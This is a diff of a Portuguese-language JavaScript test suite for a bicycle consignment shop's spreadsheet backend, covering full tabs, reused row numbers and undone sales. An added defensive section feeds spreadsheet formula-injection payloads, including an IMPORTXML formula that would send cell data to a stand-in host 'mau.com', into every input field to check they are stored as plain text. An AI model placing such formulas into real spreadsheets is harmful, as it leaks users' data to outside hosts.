@@ -11,10 +11,10 @@ const erro = f => { try { f(); } catch (e) { return e.message; } return ''; };
 console.log('A. aba cheia');
 for (const n of ['Proprietários', 'Bicicletas', 'Consignações']) caso('entrada com a aba ' + n + ' sem linha livre', () => { const g = carregar(); g.tamanhoDe(n).linhas = g.abas[n].length; g.registrarEntrada({ ...ENTRADA, donoId: '', donoNovo: 'Novo Dono' }); igual(g.linhas('Consignações').length, 4); });
 caso('correção com o Histórico cheio', () => { const g = carregar(), a = g.reg(102); g.corrigirRegistro({ id: '102', antes: a, depois: { ...a, valor: 30000 } }); g.tamanhoDe('Histórico de correções').linhas = 2; const b = g.reg(102); g.corrigirRegistro({ id: '102', antes: b, depois: { ...b, valor: 29000 } }); igual(g.linhas('Histórico de correções').length, 2); });
-caso('agendar com a aba Posts cheia', () => { const g = carregar(); g.agendarPost(POST); g.tamanhoDe('Posts').linhas = g.abas.Posts.length; g.agendarPost({ ...POST, chave: 'post-abc-999' }); igual(g.linhas('Posts').length, 4); });
+caso('agendar com a aba Posts cheia', () => { const g = carregar(); g.agendarPost(POST); g.tamanhoDe('Posts').linhas = g.abas.Posts.length; g.agendarPost({ ...POST, legenda: 'Outra', chave: 'post-abc-999' }); igual(g.linhas('Posts').length, 4); });
 caso('kit com a aba Kits cheia', () => { const g = carregar(); g.prepararTudo(); g.tamanhoDe('Kits').linhas = 1; g.tamanhoDe('Anúncios').linhas = 1; g.salvarKit(KIT); g.criarNoSite({ id: '102', preco: 31500 }); });
 caso('fotos do site com a aba Fotos cheia', () => { const g = carregar(); g.noSite = [{ title: 'Trek Madone', images: [{ src: 'https://cdn.shopify.com/a.jpg' }], variants: [{ price: '31500.00', available: true }] }]; g.prepararTudo(); g.abas.Fotos.splice(1); g.tamanhoDe('Fotos').linhas = 1; igual(g.buscarFotosNoSite().achadas, 1); });
-caso('coluna nova numa aba Posts antiga sem coluna livre', () => { const g = carregar(); g.agendarPost(POST); g.abas.Posts.forEach(l => l.splice(14)); g.tamanhoDe('Posts').colunas = 14; g.agendarPost({ ...POST, chave: 'post-abc-999' }); });
+caso('coluna nova numa aba Posts antiga sem coluna livre', () => { const g = carregar(); g.agendarPost(POST); g.abas.Posts.forEach(l => l.splice(14)); g.tamanhoDe('Posts').colunas = 14; g.agendarPost({ ...POST, legenda: 'Outra', chave: 'post-abc-999' }); });
 
 console.log('B. número reaproveitado');
 caso('última linha apagada à mão: a bike nova não herda o anúncio da outra', () => { const g = carregar(); g.salvarFotosDaBike({ id: '103', chave: 'foto-123456', fotos: [FOTO] }); g.salvarKit({ ...KIT, id: '103', descricao: 'Rodas Roval', preco: 5000 }); g.folha('Consignações').deleteRow(4); const r = g.registrarEntrada(ENTRADA); const f = g.fichaDaBike(r.id); igual(f.fotos, [], 'fotos da ' + r.id); igual(g.listarAnuncios().kits.filter(k => k.id === r.id).length, 0); });
@@ -182,6 +182,22 @@ rodar('desfazer uma venda que o Google cortou: a bike volta como era', g => { er
 rodar('venda cortada, terminada de novo e desfeita: nada da venda fica na linha', nada, g => g.registrarSaida({ ...VENDA, chave: 'v8', observacoes: 'pix' }), g => { g.registrarSaida({ ...VENDA, chave: 'v8', observacoes: 'pix' }); g.e = erro(() => g.desfazerSaida(desfaz)); }, g => { const r = g.reg(102); return iguais([g.e, r.status, r.valor, r.obs, r.loja, r.saida], ['', 'Em estoque', 31500, 'risco no quadro', '', '']); });
 rodar('vendida, reaberta por correção, vendida de novo com corte e desfeita: vale a planilha, não a primeira venda', g => { g.registrarSaida(VENDA); const a = g.reg(102); g.corrigirRegistro({ id: '102', antes: a, depois: { ...a, status: 'Em estoque', valor: 29900, obs: 'pneu novo' } }); }, g => g.registrarSaida({ ...VENDA, chave: 'v7' }), g => { g.registrarSaida({ ...VENDA, chave: 'v7' }); g.e = erro(() => g.desfazerSaida({ ...desfaz, valor: 29900, obs: 'pneu novo' })); }, g => { const r = g.reg(102); return iguais([g.e, r.status, r.valor, r.obs, r.loja, r.saida], ['', 'Em estoque', 29900, 'pneu novo', '', '']); });
 rodar('trocar o dono e tocar de novo: número e nome da mesma pessoa', nada, g => { const a = g.a = g.reg(102); g.corrigirRegistro({ id: '102', antes: a, depois: { ...a, donoId: '1' } }); }, g => { const a = g.a || g.reg(102); g.e = erro(() => g.corrigirRegistro({ id: '102', antes: a, depois: { ...a, donoId: '1' } })); }, g => iguais([g.e, g.reg(102).donoId, g.reg(102).dono], ['', '1', 'Beatriz Almeida']));
+
+console.log('Z. fórmula digitada num campo');
+// =IMPORTXML(...) numa célula mandaria os dados da planilha para fora. Todo texto que alguém digita tem de entrar como texto.
+for (const mau of ['=IMPORTXML("http://mau.com?"&A1,"//a")', '+HYPERLINK("http://mau.com")', '-1+cmd', '@SUM(1)', '\t=1+1', '\n=1+1']) caso('nenhum campo grava ' + JSON.stringify(mau.slice(0, 16)), () => {
+  const g = carregar(), viva = [], texto = []; g.recusa = (n, c, v) => { if (typeof v === 'string') { if (/^\s*[=+@]|^\s*-\d+\+/.test(v)) viva.push(n + '.' + c); else if (v.includes(mau.trim())) texto.push(n + '.' + c); } return false; };
+  const tentar = fn => { try { fn(); } catch (e) { /* recusar o campo também serve */ } };
+  const campos = (base, fn) => { for (const k of [...Object.keys(base), 'observacoes', 'obs', 'contato', 'contatoNovo', 'donoNovo', 'cidade', 'cidadeNova', 'modelo', 'categoria', 'tamanho', 'material', 'compradorNome', 'compradorContato']) if (typeof base[k] !== 'object') tentar(() => fn({ ...base, [k]: mau, chave: k === 'chave' ? mau : (base.chave ? 'post-' + k.toLowerCase() + '-1' : 'c-' + k) })); };
+  campos({ ...ENTRADA, donoId: '', donoNovo: 'Novo' }, x => g.registrarEntrada(x)); campos(ENTRADA, x => g.registrarEntrada(x)); campos({ ...ENTRADA, tipo: 'Componente' }, x => g.registrarEntrada(x));
+  campos(KIT, x => g.salvarKit(x)); campos(POST, x => g.agendarPost(x)); campos({ ...POST, curiosidade: true }, x => g.agendarPost(x));
+  const a = g.reg(102); campos(a, x => g.corrigirRegistro({ id: '102', antes: g.reg(102), depois: { ...a, ...x } }));
+  campos({ donoId: '2', nome: 'Caio', contato: '34999990000', cidade: 'Uberaba' }, x => g.salvarContatoDoCliente && g.salvarContatoDoCliente(x));
+  campos(VENDA, x => { g.registrarSaida(x); });
+  if (viva.length) throw new Error('entrou como fórmula em ' + [...new Set(viva)].join(', '));
+  if (!/^\s*-1/.test(mau) && new Set(texto).size < 5) throw new Error('o teste não chegou às células: ' + [...new Set(texto)].join(', '));
+  g.alcance = new Set(texto).size; console.log('      ' + g.alcance + ' colunas receberam o texto');
+});
 
 console.log(ruins ? '\n❌ ' + ruins + ' de ' + feitos + ' falharam' : '\n' + feitos + ' casos do servidor passaram');
 process.exitCode = ruins ? 1 : 0;
